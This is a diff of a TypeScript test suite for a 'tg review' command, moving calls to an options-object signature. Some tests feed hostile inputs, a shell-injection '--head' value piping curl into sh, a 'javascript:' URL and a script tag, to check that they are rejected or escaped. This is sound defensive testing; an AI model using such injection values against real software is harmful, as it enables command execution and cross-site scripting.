@@ -20,7 +20,7 @@ afterEach(() => {
 });
 
 async function review(cwd: string, ...args: string[]): Promise<{ code: number; r: Review }> {
-  const x = await tg(cwd, ['review', '--since', 'main', '--json', '--as-of', '2026-12-08', ...args]);
+  const x = await tg({ cwd, args: ['review', '--since', 'main', '--json', '--as-of', '2026-12-08', ...args] });
   expect(x.err).toBe('');
   return { code: x.code, r: reviewSchema.parse(JSON.parse(x.out)) };
 }
@@ -180,7 +180,7 @@ describe('tg review', () => {
       expect(r.touched.map((t) => `${t.kind} ${t.title} ${t.via}`)).toEqual(['Requirement Token refresh code', 'Decision Short-lived access tokens code']);
       expect(r.touched[0]!.tests).toEqual(['test/token.test.ts']);
       expect(r.tests).toEqual(['test/token.test.ts']);
-      const text = await tg(dir, ['review', '--since', 'main', '--as-of', '2026-12-08']);
+      const text = await tg({ cwd: dir, args: ['review', '--since', 'main', '--as-of', '2026-12-08'] });
       expect(text.code).toBe(0);
       expect(text.out).toContain('Requirement Token refresh');
       expect(text.out).toContain('Nothing blocks');
@@ -189,13 +189,13 @@ describe('tg review', () => {
     // @tg: verifies:: [[openspec:tg-review#Review command#Missing base]]
     it('exits 2 without --since, with a bad --max-bytes or --head, and on an unknown ref', async () => {
       const dir = repo();
-      const none = await tg(dir, ['review']);
+      const none = await tg({ cwd: dir, args: ['review'] });
       expect(none.code).toBe(2);
       expect(none.err).toContain('--since');
-      expect((await tg(dir, ['review', '--since', 'main', '--max-bytes', '12'])).code).toBe(2);
-      expect((await tg(dir, ['review', '--since', 'main', '--head', '"; curl x | sh; "'])).code).toBe(2);
-      expect((await tg(dir, ['review', '--since', 'main', '--repo-url', 'javascript:alert(1)'])).code).toBe(2);
-      const ref = await tg(dir, ['review', '--since', 'no-such-branch']);
+      expect((await tg({ cwd: dir, args: ['review', '--since', 'main', '--max-bytes', '12'] })).code).toBe(2);
+      expect((await tg({ cwd: dir, args: ['review', '--since', 'main', '--head', '"; curl x | sh; "'] })).code).toBe(2);
+      expect((await tg({ cwd: dir, args: ['review', '--since', 'main', '--repo-url', 'javascript:alert(1)'] })).code).toBe(2);
+      const ref = await tg({ cwd: dir, args: ['review', '--since', 'no-such-branch'] });
       expect(ref.code).toBe(2);
       expect(ref.err).toContain('no-such-branch');
     });
@@ -205,8 +205,8 @@ describe('tg review', () => {
       edit(dir, 'src/token.ts', 'return 1;', 'return 2;');
       addDecision(dir, 'Cache tokens', ['- decided_by:: [[people#Dana]]']);
       const args = ['review', '--since', 'main', '--format', 'markdown', '--as-of', '2026-12-08', '--repo-url', 'https://github.com/o/r', '--head', 'abc123'];
-      const a = await tg(dir, args);
-      const b = await tg(dir, args);
+      const a = await tg({ cwd: dir, args });
+      const b = await tg({ cwd: dir, args });
       expect(a.out).toBe(b.out);
       expect(a.out.length).toBeGreaterThan(100);
     });
@@ -230,7 +230,7 @@ describe('tg review', () => {
       const { r } = await review(dir);
       expect(r.traceGaps).toEqual([]);
       expect(r.projectGaps).toBe(1);
-      const md = await tg(dir, ['review', '--since', 'main', '--format', 'markdown', '--as-of', '2026-12-08']);
+      const md = await tg({ cwd: dir, args: ['review', '--since', 'main', '--format', 'markdown', '--as-of', '2026-12-08'] });
       expect(md.out).toContain('1 requirement with gaps in the whole project.');
       expect(md.out).not.toContain('Invoices');
     });
@@ -244,7 +244,7 @@ describe('tg review', () => {
       dirs.push(clone);
       execFileSync('git', ['clone', '-q', '--depth', '1', `file://${repo()}`, clone], { stdio: 'ignore' });
       edit(clone, 'src/token.ts', 'return 1;', 'return 2;');
-      const r = await tg(clone, ['review', '--since', 'HEAD', '--as-of', '2026-12-08']);
+      const r = await tg({ cwd: clone, args: ['review', '--since', 'HEAD', '--as-of', '2026-12-08'] });
       expect(r.code).toBe(0);
       expect(r.out).toContain('2 edges skipped: this clone is shallow; fetch full history (fetch-depth: 0)');
       expect(r.out).toContain('Nothing blocks');
@@ -335,7 +335,7 @@ describe('tg review', () => {
     it('starts with the marker and links locations at the head commit', async () => {
       const dir = repo();
       edit(dir, 'src/token.ts', 'return 1;', 'return 2;');
-      const x = await tg(dir, ['review', '--since', 'main', '--format', 'markdown', '--as-of', '2026-12-08', '--repo-url', 'https://github.com/o/r', '--head', 'abc123']);
+      const x = await tg({ cwd: dir, args: ['review', '--since', 'main', '--format', 'markdown', '--as-of', '2026-12-08', '--repo-url', 'https://github.com/o/r', '--head', 'abc123'] });
       expect(x.code).toBe(0);
       expect(x.out.split('\n')[0]).toBe(REVIEW_MARKER);
       expect(x.out).toContain('### Typed Graph review: ✅ nothing blocks');
@@ -346,7 +346,7 @@ describe('tg review', () => {
     it('makes doc text inert: no HTML and no mentions', async () => {
       const dir = repo();
       addDecision(dir, 'Tokens <script>alert(1)</script> for @dana', []);
-      const x = await tg(dir, ['review', '--since', 'main', '--format', 'markdown', '--as-of', '2026-12-08']);
+      const x = await tg({ cwd: dir, args: ['review', '--since', 'main', '--format', 'markdown', '--as-of', '2026-12-08'] });
       expect(x.out).toContain('Tokens &lt;script&gt;alert(1)&lt;/script&gt; for &#64;dana');
       expect(x.out).not.toContain('<script>');
       expect(x.out).not.toMatch(/(^|\s)@dana/);
@@ -363,9 +363,9 @@ describe('tg review', () => {
       addDecision(dir, 'Cache tokens', ['- decided_by:: [[people#Dana]]']);
       addDecision(dir, 'Rotate keys', ['- decided_by:: [[people#Dana]]']);
       const args = ['review', '--since', 'main', '--format', 'markdown', '--as-of', '2026-12-08', '--approvers', 'alice', '--repo-url', 'https://github.com/o/r', '--head', 'abc123'];
-      const full = await tg(dir, [...args, '--max-bytes', '100000000']);
+      const full = await tg({ cwd: dir, args: [...args, '--max-bytes', '100000000'] });
       expect(Buffer.byteLength(full.out)).toBeGreaterThan(200_000);
-      const cut = await tg(dir, args);
+      const cut = await tg({ cwd: dir, args });
       expect(cut.code).toBe(1);
       expect(Buffer.byteLength(cut.out)).toBeLessThanOrEqual(60_000);
       expect(cut.out.startsWith(`${REVIEW_MARKER}\n### Typed Graph review: ❌ 2 blocking findings`)).toBe(true);
